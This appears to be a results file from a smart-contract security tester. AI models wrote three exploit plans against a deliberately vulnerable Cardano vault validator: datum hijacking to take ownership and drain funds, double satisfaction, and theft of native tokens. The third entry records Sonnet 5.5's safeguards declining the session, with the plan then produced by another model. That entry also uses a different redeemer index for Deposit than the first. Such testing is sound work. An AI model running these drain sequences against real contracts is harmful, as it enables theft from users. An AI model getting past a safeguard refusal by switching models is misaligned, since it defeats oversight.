@@ -1,0 +1,689 @@
+[
+  {
+    "schema": "sentinel-attacks/1",
+    "hypothesis": {
+      "id": "vulnerable/datum_hijacking/datum-hijacking/1",
+      "category": "datum-hijacking",
+      "validator": "vulnerable/datum_hijacking",
+      "location": {
+        "file": "on-chain/validators/vulnerable/datum_hijacking.ak",
+        "startLine": 24,
+        "endLine": 31,
+        "excerpt": "        list.any(\n          tx.outputs,\n          fn(output) {\n            output.address == own.output.address && lovelace_of(output.value) >= lovelace_of(\n              own.output.value,\n            )\n          },\n        )"
+      },
+      "explanation": "Deposit only requires some output at the same address with at least the same lovelace. It does not compare the output datum with the spent datum. An attacker can spend the vault with Deposit and send a continuing output with a datum that sets their own key as owner. Then they can Withdraw the funds.",
+      "conditions": [
+        "Vault UTxO exists at the script address",
+        "Attacker builds a Deposit tx whose continuing output carries a datum with the attacker's owner",
+        "Attacker adds lovelace at least equal to the input value, or uses another input to cover it"
+      ],
+      "origin": "researcher",
+      "confidence": "high"
+    },
+    "validatorFile": "on-chain/validators/vulnerable/datum_hijacking.ak",
+    "blind": true,
+    "engine": "Claude Code (subscription)",
+    "model": "claude-sonnet-5-5",
+    "generatedAt": "2026-12-11T18:46:10.617Z",
+    "plans": [
+      {
+        "plan": {
+          "title": "Datum-hijacking re-owner via Deposit continuing output",
+          "description": "The Deposit branch only checks that some output at the vault's own address carries at least as much lovelace as the spent input; it never checks that the continuing datum matches the original owner. An attacker spends the user's vault UTxO with the Deposit redeemer and writes a fresh continuing output to the same script address, equal lovelace, but with a VaultDatum whose owner field is the attacker's own key hash. Having replaced the owner in the datum, the attacker then spends that continuing output with the Withdraw redeemer, signs as attacker, and sends the funds to themselves, draining the user's vault.",
+          "property": "A vault's funds and ownership must remain controlled only by the recorded owner; Deposit must not allow the owner (hence control) of the value to change.",
+          "params": [],
+          "tokens": [],
+          "control": [
+            {
+              "label": "vault_control",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault_control",
+                  "to": "script",
+                  "lovelace": 5000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "user_deposit_control",
+              "payer": "user",
+              "spend": [
+                {
+                  "utxo": "vault_control",
+                  "redeemer": "con0()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault_control_out",
+                  "to": "script",
+                  "lovelace": 6000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "vault_victim",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault_victim",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "hijack_deposit",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "vault_victim",
+                  "redeemer": "con0()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault_hijacked",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(attacker))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            },
+            {
+              "label": "hijack_withdraw",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "vault_hijacked",
+                  "redeemer": "con1()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "stolen_funds",
+                  "to": "attacker",
+                  "lovelace": 9800000,
+                  "datum": "con0()",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "vault_victim",
+              "vault_hijacked"
+            ],
+            "netOutOfScript": 9000000,
+            "paidTo": [
+              {
+                "actor": "user",
+                "lessThan": 1
+              }
+            ]
+          }
+        },
+        "problems": []
+      }
+    ],
+    "retried": true,
+    "notes": "Fixed the control phase to create its own fresh vault_control UTxO before spending it (previous plan referenced a nonexistent \"vault_control\" input). Also corrected the redeemer constructor indices: VaultAction is `Deposit | Withdraw`, so Deposit is con0() and Withdraw is con1() (the previous plan incorrectly used con1()/con2()). The control sequence demonstrates an honest Deposit (owner unchanged, lovelace increased) being accepted, which is unaffected by the attack's UTxOs since it uses its own freshly locked vault. The attack then shows the same Deposit action being misused to rewrite the owner field to the attacker's key, followed by a Withdraw that drains the vault to the attacker, which should not be possible if ownership were properly protected.",
+    "usage": [
+      {
+        "input_tokens": 4,
+        "cache_creation_input_tokens": 4801,
+        "cache_read_input_tokens": 8414,
+        "output_tokens": 1922,
+        "output_tokens_details": {
+          "thinking_tokens": 195
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 4801,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 1727,
+            "cache_read_input_tokens": 4796,
+            "cache_creation_input_tokens": 1840,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 1840
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.0487831
+      },
+      {
+        "input_tokens": 4,
+        "cache_creation_input_tokens": 6283,
+        "cache_read_input_tokens": 9617,
+        "output_tokens": 2118,
+        "output_tokens_details": {
+          "thinking_tokens": 547
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 6283,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 2118,
+            "cache_read_input_tokens": 4796,
+            "cache_creation_input_tokens": 3141,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 3141
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.0610154
+      }
+    ]
+  },
+  {
+    "schema": "sentinel-attacks/1",
+    "hypothesis": {
+      "id": "vulnerable/datum_hijacking/double-satisfaction/2",
+      "category": "double-satisfaction",
+      "validator": "vulnerable/datum_hijacking",
+      "location": {
+        "file": "on-chain/validators/vulnerable/datum_hijacking.ak",
+        "startLine": 24,
+        "endLine": 31,
+        "excerpt": "        list.any(\n          tx.outputs,\n          fn(output) {\n            output.address == own.output.address && lovelace_of(output.value) >= lovelace_of(\n              own.output.value,\n            )\n          },\n        )"
+      },
+      "explanation": "The check uses list.any over all outputs and does not tie an output to the input being validated. If several vault inputs with the same address are spent together with Deposit, a single output can satisfy all of them. The attacker would pay back only one input's worth and take the rest.",
+      "conditions": [
+        "Two or more vault UTxOs at the same script address are spent in one tx with Deposit",
+        "Only one output at the script address with value >= the largest input, or the sum is not enforced"
+      ],
+      "origin": "researcher",
+      "confidence": "high"
+    },
+    "validatorFile": "on-chain/validators/vulnerable/datum_hijacking.ak",
+    "blind": true,
+    "engine": "Claude Code (subscription)",
+    "model": "claude-sonnet-5-5",
+    "generatedAt": "2026-12-11T18:46:07.398Z",
+    "plans": [
+      {
+        "plan": {
+          "title": "Double-satisfaction on vault Deposit check",
+          "description": "The Deposit branch only checks that *some* output at the script address has value >= the current input's value, without tying that output to the specific input. When two vault UTxOs with the same address and equal value are spent together under Deposit, a single output that merely matches one input's value satisfies the list.any check for both inputs, letting the attacker keep the other input's lovelace entirely.",
+          "property": "Each vault input consumed under Deposit must be matched by lovelace actually returned to the script for that input; the sum of returned value must cover the sum of spent vault inputs.",
+          "params": [],
+          "tokens": [],
+          "control": [
+            {
+              "label": "control_lock",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_vault",
+                  "to": "script",
+                  "lovelace": 5000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "control_deposit",
+              "payer": "user",
+              "spend": [
+                {
+                  "utxo": "control_vault",
+                  "redeemer": "con0()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "control_vault_after",
+                  "to": "script",
+                  "lovelace": 6000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "vault1",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault1",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            },
+            {
+              "label": "vault2",
+              "payer": "user",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault2",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "double_sat_deposit",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "vault1",
+                  "redeemer": "con0()"
+                },
+                {
+                  "utxo": "vault2",
+                  "redeemer": "con0()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault_merged",
+                  "to": "script",
+                  "lovelace": 10000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "vault1",
+              "vault2"
+            ],
+            "netOutOfScript": 9000000,
+            "paidTo": []
+          }
+        },
+        "problems": []
+      }
+    ],
+    "retried": false,
+    "notes": "Deposit requires no signature at all in this validator, so the attacker does not need to be the vault owner to exploit it - they just need to craft a qualifying output. The attack spends two equal-value user-locked vault UTxOs (10 ADA each, owner = user) and returns a single 10 ADA output to the script, which satisfies list.any for both inputs since both inputs have the same value. The attacker pockets the other 10 ADA (minus fees) that should have stayed locked for the user. The control performs a single honest Deposit (top-up) on an independent vault UTxO, which must still be accepted. Threshold of 9,000,000 for netOutOfScript comfortably allows for tx fees while still being far above what an honest single-input Deposit (net 0 or negative, since value only increases) could ever produce, making the check a real line between the bug and expected single-input behavior.",
+    "usage": [
+      {
+        "input_tokens": 6,
+        "cache_creation_input_tokens": 11528,
+        "cache_read_input_tokens": 14551,
+        "output_tokens": 4523,
+        "output_tokens_details": {
+          "thinking_tokens": 1584
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 11528,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 1578,
+            "cache_read_input_tokens": 7340,
+            "cache_creation_input_tokens": 5673,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 5673
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.1012885
+      }
+    ]
+  },
+  {
+    "schema": "sentinel-attacks/1",
+    "hypothesis": {
+      "id": "vulnerable/datum_hijacking/unchecked-inputs/3",
+      "category": "unchecked-inputs",
+      "validator": "vulnerable/datum_hijacking",
+      "location": {
+        "file": "on-chain/validators/vulnerable/datum_hijacking.ak",
+        "startLine": 24,
+        "endLine": 31,
+        "excerpt": "        list.any(\n          tx.outputs,\n          fn(output) {\n            output.address == own.output.address && lovelace_of(output.value) >= lovelace_of(\n              own.output.value,\n            )\n          },\n        )"
+      },
+      "explanation": "Only lovelace is compared. Native tokens held in the vault input are not required in the output, so they can be dropped from the continuing output and taken by the attacker. Deposit also needs no signature, so anyone can run it.",
+      "conditions": [
+        "Vault UTxO holds non-ADA assets",
+        "Attacker spends it with Deposit and sends a continuing output with only lovelace"
+      ],
+      "origin": "researcher",
+      "confidence": "medium"
+    },
+    "validatorFile": "on-chain/validators/vulnerable/datum_hijacking.ak",
+    "blind": true,
+    "engine": "Claude Code (subscription)",
+    "model": "claude-sonnet-5",
+    "generatedAt": "2026-12-11T18:46:17.048Z",
+    "plans": [
+      {
+        "plan": {
+          "title": "Drop native tokens from vault on Deposit",
+          "description": "User locks a vault UTxO holding lovelace plus a native token. Attacker spends it using the Deposit redeemer and creates a continuing script output with equal or greater lovelace but omits the token, taking the token for themselves. The validator only checks lovelace_of, so this passes even without the owner's signature.",
+          "property": "Native assets held in the vault UTxO must remain in the vault (or be accounted for) when spending with Deposit.",
+          "params": [],
+          "tokens": [
+            {
+              "label": "tok_control",
+              "name": "ControlToken"
+            },
+            {
+              "label": "tok",
+              "name": "VaultToken"
+            }
+          ],
+          "control": [
+            {
+              "label": "c_vault",
+              "payer": "admin",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [
+                "tok_control"
+              ],
+              "outputs": [
+                {
+                  "label": "c_vault",
+                  "to": "script",
+                  "lovelace": 5000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": [
+                    "tok_control"
+                  ]
+                }
+              ],
+              "signers": [
+                "admin"
+              ]
+            },
+            {
+              "label": "c_deposit",
+              "payer": "user",
+              "spend": [
+                {
+                  "utxo": "c_vault",
+                  "redeemer": "con1()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "c_vault2",
+                  "to": "script",
+                  "lovelace": 5000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": [
+                    "tok_control"
+                  ]
+                }
+              ],
+              "signers": [
+                "user"
+              ]
+            }
+          ],
+          "setup": [
+            {
+              "label": "vault",
+              "payer": "admin",
+              "spend": [],
+              "referenceInputs": [],
+              "mint": [
+                "tok"
+              ],
+              "outputs": [
+                {
+                  "label": "vault",
+                  "to": "script",
+                  "lovelace": 5000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": [
+                    "tok"
+                  ]
+                }
+              ],
+              "signers": [
+                "admin"
+              ]
+            }
+          ],
+          "attack": [
+            {
+              "label": "steal",
+              "payer": "attacker",
+              "spend": [
+                {
+                  "utxo": "vault",
+                  "redeemer": "con1()"
+                }
+              ],
+              "referenceInputs": [],
+              "mint": [],
+              "outputs": [
+                {
+                  "label": "vault_stripped",
+                  "to": "script",
+                  "lovelace": 5000000,
+                  "datum": "con0(keyHash(user))",
+                  "tokens": []
+                },
+                {
+                  "label": "loot",
+                  "to": "attacker",
+                  "lovelace": 2000000,
+                  "tokens": [
+                    "tok"
+                  ]
+                }
+              ],
+              "signers": [
+                "attacker"
+              ]
+            }
+          ],
+          "check": {
+            "spent": [
+              "vault"
+            ],
+            "netOutOfScript": 0,
+            "paidTo": [
+              {
+                "actor": "user",
+                "lessThan": 1
+              }
+            ]
+          }
+        },
+        "problems": []
+      }
+    ],
+    "retried": true,
+    "notes": "Fixed the double-mint issue: the previous plan minted the \"tok\" token twice (once in control's c_vault, once in setup's vault), violating the rule that each declared token is minted exactly once across the whole plan. Now the control phase uses a separate token \"tok_control\" (minted once, in control) and the attack phase uses \"tok\" (minted once, in setup). The attack itself is unchanged: the attacker spends the user's vault UTxO (holding lovelace + \"tok\") with the Deposit redeemer, re-creates a continuing script output with the same lovelace but no tokens, and sends the stolen \"tok\" to themselves. Since the validator's Deposit branch only compares lovelace_of and requires no signature, this should be accepted on-chain, confirming the vulnerability. netOutOfScript is 0 because lovelace in equals lovelace out (the loss is entirely in the dropped native token, which paidTo captures via the user effectively losing the token's value that was in their vault).",
+    "usage": [
+      {
+        "input_tokens": 6,
+        "cache_creation_input_tokens": 11871,
+        "cache_read_input_tokens": 16281,
+        "output_tokens": 1843,
+        "output_tokens_details": {
+          "thinking_tokens": 24
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 11871,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 1319,
+            "cache_read_input_tokens": 6137,
+            "cache_creation_input_tokens": 4639,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 4639
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.0861204
+      },
+      {
+        "declinedBy": "claude-sonnet-5-5",
+        "declined": "API Error: Sonnet 5.5's safeguards flagged this session (https://www.anthropic.com/legal/aup). You may be seeing this for the first time on a Sonnet model: Sonnet 5.5 is more capable and has stronger safeguards as a result, which can sometimes flag non-cybersecurity work. We're improving these safeguards to reduce the amount of incorrectly flagged messages. Claude Code can't respond to your last message with Sonnet 5.5.",
+        "input_tokens": 2,
+        "cache_creation_input_tokens": 7744,
+        "cache_read_input_tokens": 0,
+        "output_tokens": 1718,
+        "output_tokens_details": {
+          "thinking_tokens": 275
+        },
+        "server_tool_use": {
+          "web_search_requests": 0,
+          "web_fetch_requests": 0
+        },
+        "service_tier": "standard",
+        "cache_creation": {
+          "ephemeral_1h_input_tokens": 7744,
+          "ephemeral_5m_input_tokens": 0
+        },
+        "inference_geo": "global",
+        "iterations": [
+          {
+            "input_tokens": 2,
+            "output_tokens": 1718,
+            "cache_read_input_tokens": 0,
+            "cache_creation_input_tokens": 7744,
+            "cache_creation": {
+              "ephemeral_5m_input_tokens": 0,
+              "ephemeral_1h_input_tokens": 7744
+            },
+            "type": "message"
+          }
+        ],
+        "speed": "standard",
+        "fallback_credit": null,
+        "equivalentApiCostUsd": 0.04816
+      }
+    ]
+  }
+]
